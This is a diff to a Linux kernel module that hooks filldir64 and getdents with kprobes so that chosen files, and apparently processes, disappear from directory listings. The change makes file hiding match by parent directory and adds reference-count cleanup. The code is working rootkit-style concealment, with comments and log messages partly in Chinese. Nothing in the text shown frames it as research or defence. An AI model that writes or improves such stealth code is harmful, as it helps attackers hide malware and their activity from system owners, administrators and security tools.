@@ -7,6 +7,7 @@
 #include <linux/fs.h>
 #include <linux/dcache.h>
 #include <linux/err.h>
+#include <linux/file.h>
 #include <linux/string.h>
 #include <linux/slab.h>
 #include <linux/limits.h>
@@ -19,6 +20,7 @@
 #define MAX_HIDDEN_FILES 16
 #define MAX_HIDDEN_PIDS  64
 static char  hidden_files[MAX_HIDDEN_FILES][NAME_MAX];
+static struct dentry *hidden_file_dirs[MAX_HIDDEN_FILES];
 static int   hidden_file_count = 0;
 static pid_t hidden_pids[MAX_HIDDEN_PIDS];
 static int   hidden_pid_count = 0;
@@ -80,14 +82,21 @@ static int ensure_registered(void)
 	g_QM_hide_probes = kp_filldir_n + g_pid_probe_count;
 	return ret;
 }
-static bool name_is_hidden_file(const char *name, int namlen)
+static bool name_is_hidden_file(const char *name, int namlen,
+				const struct dentry *dir, bool check_dir)
 {
 	int i;
 	for (i = 0; i < hidden_file_count; i++)
 	{
 		if (namlen == (int)strlen(hidden_files[i]) &&
-		    strncmp(name, hidden_files[i], namlen) == 0)
-			return true;
+		    strncmp(name, hidden_files[i], namlen) == 0) {
+			if (!check_dir)
+				return true;
+			if (!hidden_file_dirs[i])
+				return true;	/* 解析不到父目录时退回按文件名 */
+			if (dir && hidden_file_dirs[i] == dir)
+				return true;
+		}
 	}
 	return false;
 }
@@ -131,7 +140,7 @@ static int filldir64_pre_handler(struct kprobe *p, struct pt_regs *regs)
 	g_QM_hide_calls++;
 	if (!name || namlen <= 0 || namlen >= NAME_MAX)
 		return 0;
-	if (name_is_hidden_file(name, namlen))
+	if (name_is_hidden_file(name, namlen, NULL, false))
 	{
 		g_QM_hide_hits++;
 		regs->regs[1] = (unsigned long)dot_name;
@@ -146,6 +155,7 @@ static int filldir64_pre_handler(struct kprobe *p, struct pt_regs *regs)
 struct hide_gd_args {
 	void __user *buf;
 	unsigned int count;
+	int fd;
 };
 #define HIDE_GD_MAX 3
 static struct kretprobe hide_gd_krp[HIDE_GD_MAX];
@@ -168,6 +178,7 @@ static int hide_gd_entry_ptregs(struct kretprobe_instance *ri,
 		return 0;
 	a->buf = (void __user *)uregs->regs[1];
 	a->count = (unsigned int)uregs->regs[2];
+	a->fd = (int)uregs->regs[0];
 	return 0;
 }
 
@@ -180,9 +191,11 @@ static int hide_gd_entry_direct(struct kretprobe_instance *ri,
 	g_QM_hide_entry++;
 	a->buf = (void __user *)regs->regs[1];
 	a->count = (unsigned int)regs->regs[2];
+	a->fd = (int)regs->regs[0];
 	return 0;
 }
-static int hide_gd_validate(void __user *buf, long n, bool *valid)
+static int hide_gd_validate(void __user *buf, long n, bool *valid,
+			    const struct dentry *dir)
 {
 	unsigned long pos = 0;
 	int hidden = 0;
@@ -207,7 +220,7 @@ static int hide_gd_validate(void __user *buf, long n, bool *valid)
 			return 0;
 		if (name[namlen - 1] != '\0')
 			return 0;
-		if (name_is_hidden_file(name, namlen - 1))
+		if (name_is_hidden_file(name, namlen - 1, dir, true))
 			hidden++;
 		pos += reclen;
 	}
@@ -220,19 +233,27 @@ static int hide_gd_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
 {
 	struct hide_gd_args *a = (void *)ri->data;
 	long n = (long)regs_return_value(regs);
+	struct file *file;
+	struct dentry *dir = NULL;
 	unsigned long rpos = 0, wpos = 0;
 	bool valid = false;
 	int hidden;
 	g_QM_hide_calls++;
 	if (n <= 0 || !a->buf)
 		return 0;
-	if (!READ_ONCE(hidden_file_count) && !READ_ONCE(hidden_pid_count))
+	if (!READ_ONCE(hidden_file_count))
 		return 0;
 	if (current->tgid <= 1)
 		return 0;
-	hidden = hide_gd_validate(a->buf, n, &valid);
+	file = fget(a->fd);
+	if (file) {
+		if (file->f_path.dentry)
+			dir = dget(file->f_path.dentry);
+		fput(file);
+	}
+	hidden = hide_gd_validate(a->buf, n, &valid, dir);
 	if (!valid || hidden == 0)
-		return 0;
+		goto out;
 	while (rpos + 19 <= (unsigned long)n) {
 		u8 hdr[19];
 		u16 reclen;
@@ -240,13 +261,13 @@ static int hide_gd_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
 		char name[NAME_MAX + 1];
 		if (QM_copy_from_user_nofault(hdr,
 				(const u8 __user *)a->buf + rpos, sizeof(hdr)))
-			return 0;
+			goto out;
 		reclen = *(u16 *)(hdr + 16);
 		namlen = (int)reclen - 19;
 		if (QM_copy_from_user_nofault(name,
 				(const u8 __user *)a->buf + rpos + 19, namlen))
-			return 0;
-		if (name_is_hidden_file(name, namlen - 1)) {
+			goto out;
+		if (name_is_hidden_file(name, namlen - 1, dir, true)) {
 			g_QM_hide_hits++;
 			rpos += reclen;
 			continue;
@@ -262,6 +283,9 @@ static int hide_gd_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
 		rpos += reclen;
 	}
 	kh_regs_set_return_value(regs, wpos);
+out:
+	if (dir)
+		dput(dir);
 	return 0;
 }
 static const struct {
@@ -527,22 +551,38 @@ int QM_hide_mode_get(void)
 int hide_file(const char *path)
 {
 	const char *base;
+	struct dentry *dir = NULL;
+	struct path p;
 	int i;
 	int ret;
 	base = strrchr(path, '/');
 	base = base ? base + 1 : path;
 	if (strlen(base) >= NAME_MAX)
 		return -EINVAL;
+	if (kern_path(path, LOOKUP_PARENT, &p) == 0) {
+		dir = dget(p.dentry);
+		path_put(&p);
+	}
 	if (hidden_file_count >= MAX_HIDDEN_FILES)
-		return -ENOSPC;
+		goto enospc;
 	for (i = 0; i < hidden_file_count; i++)
-		if (!strcmp(hidden_files[i], base))
+		if (!strcmp(hidden_files[i], base) &&
+		    hidden_file_dirs[i] == dir) {
+			if (dir)
+				dput(dir);
 			return ensure_registered();
-	strncpy(hidden_files[hidden_file_count++], base, NAME_MAX - 1);
+		}
+	strncpy(hidden_files[hidden_file_count], base, NAME_MAX - 1);
+	hidden_file_dirs[hidden_file_count] = dir;
+	hidden_file_count++;
 	ret = ensure_registered();
 	if (ret)
 		pr_info("[QM-hide] hide_file(%s) 注册探针失败 ret=%d\n", base, ret);
 	return ret;
+enospc:
+	if (dir)
+		dput(dir);
+	return -ENOSPC;
 }
 int hide_process(pid_t pid)
 {
@@ -601,6 +641,8 @@ int QM_hide_reap(void)
 
 int unhide_all(void)
 {
+	int i;
+
 	if (g_pid_readdir_reg) {
 		unregister_kretprobe(&g_pid_readdir_krp);
 		g_pid_readdir_krp.kp.addr = NULL;
@@ -623,6 +665,12 @@ int unhide_all(void)
 	while (kp_filldir_n > 0)
 		unregister_kprobe(&kp_filldir[--kp_filldir_n]);
 	g_QM_hide_probes = 0;
+	for (i = 0; i < hidden_file_count; i++) {
+		if (hidden_file_dirs[i]) {
+			dput(hidden_file_dirs[i]);
+			hidden_file_dirs[i] = NULL;
+		}
+	}
 	memset(hidden_files, 0, sizeof(hidden_files));
 	memset(hidden_pids, 0, sizeof(hidden_pids));
 	hidden_file_count = 0;
